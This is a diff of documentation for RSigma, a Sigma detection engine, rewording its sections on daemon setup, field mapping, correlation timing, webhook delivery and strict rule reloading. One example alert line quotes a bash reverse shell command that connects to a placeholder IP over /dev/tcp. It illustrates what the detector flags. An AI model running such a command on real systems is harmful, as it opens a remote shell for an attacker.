@@ -38,9 +38,11 @@ rsigma engine daemon -r rules/ --strict-rules \
   --dlq file:///var/log/rsigma/undelivered.ndjson
 ```
 
-Without `--input` the daemon exits at once under systemd. It reads `stdin` by default, and systemd closes that. On any address but loopback it refuses to start without TLS and a token. Whoever can post events can also trigger alerts. The project documents a [systemd unit](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/systemd.md) and a [container image](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/docker.md).
+If the daemon starts under systemd and exits straight away, check the input setting. Without `--input` it reads `stdin`, which systemd closes in this setup.
 
-A new rule sees only events that arrive after it loads. To look back, run `rsigma engine eval -r rules/ -e @events.ndjson` over the stored logs.
+Anyone who can submit events can trigger alerts. When you bind to an address other than loopback, the daemon requires TLS and a token before it will start. The project provides a [systemd unit](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/systemd.md) and a [container image](https://github.com/timescale/rsigma/blob/main/docs/content/deployment/docker.md) you can compare with your configuration.
+
+Loading a new rule lets you check events as they arrive. If you wrote the rule in response to something that happened earlier, use `rsigma engine eval -r rules/ -e @events.ndjson` to go back through the logs you kept.
 
 ## Log source routing
 
@@ -68,7 +70,7 @@ Before reading on, try to work out why the last one matches an event with no net
 
 ## Field mapping
 
-RSigma reads pySigma [pipeline files](/docs/data-quality/field-mapping), and ships `ecs_windows`, `ecs_linux` and `sysmon`. Without the right one, a rule finds none of its fields and stays quiet. `engine explain` shows which part of a rule failed on one event.
+When you try a rule against an event you know it should match, check whether the rule and the event use the same names for the fields you're comparing. RSigma reads pySigma [pipeline files](/docs/data-quality/field-mapping) and comes with `ecs_windows`, `ecs_linux` and `sysmon`. Use `engine explain` to see where the match fails on one event.
 
 ```bash
 rsigma engine explain -r rules/whoami.yml \
@@ -137,7 +139,7 @@ Before reading on, look at these five events, one failure a day, and try to say 
 > [!SUCCESS]- Show the answer
 > `time` isn't one of the field names RSigma looks for, such as `@timestamp`, `timestamp` and `EventTime`. It falls back to the clock of the machine it runs on, and all five events arrive in the same second. With `--timestamp-field time` the alert goes away. The same happens on a live stream when a shipper reconnects and sends an hour of backlog.
 
-Restarts, repeat alerts and missing fields also change what a correlation reports.
+Once you have the count you expect, check what happens to that count if the daemon restarts during the window. The table also covers repeated alerts and events missing a field the correlation needs.
 
 | Setting | Without it |
 | --- | --- |
@@ -170,13 +172,15 @@ Bash reverse shell (high) on web01.example.com: bash -i >& /dev/tcp/192.0.2.10/4
 
 The server's name is blank in the message unless you pass `--include-event`, which fills `detection.event`. Correlations need a second entry with `kind: correlation`, where `${correlation.group_key.src_ip}` holds the address.
 
-Webhooks can lose alerts. RSigma tries each delivery three times by default and drops new ones while the queue is full, so treat the detections file as the record and ship it to wherever your team [triages alerts](/docs/scoring).
+If the message doesn't reach your team, compare the webhook deliveries with the detections file. RSigma makes three attempts per delivery by default and can drop new messages while the queue is full. Keep the file as your record of matches and ship it to the system where your team [triages alerts](/docs/scoring).
 
 ## Rule changes
 
-A broken rule file takes its rule out of the running daemon. It reloads when a file in the rule folder changes, logs the one it can't parse, and counts the reload as a success. In a test with one broken file, the daemon went from three detection rules to two while `rsigma_reloads_failed_total` stayed at 0.
+The daemon reloads the whole folder when a file changes. If you've put a typo in one of your rules and the daemon can't parse the file, it can log the error and carry on with the rest of the folder.
 
-`--strict-rules` refuses the file. All three rules keep running and the counter goes up, so alert on it, as the daemon stays on yesterday's rules until someone fixes the file.
+That counts as a successful reload. In a test with one broken file, the rule count fell from three to two and `rsigma_reloads_failed_total` stayed at 0.
+
+With `--strict-rules`, the daemon rejects the update and keeps all three rules running. Set an alert on the counter, which now goes up on a failed reload, so someone knows to fix the file.
 
 ## Backtests in CI
 
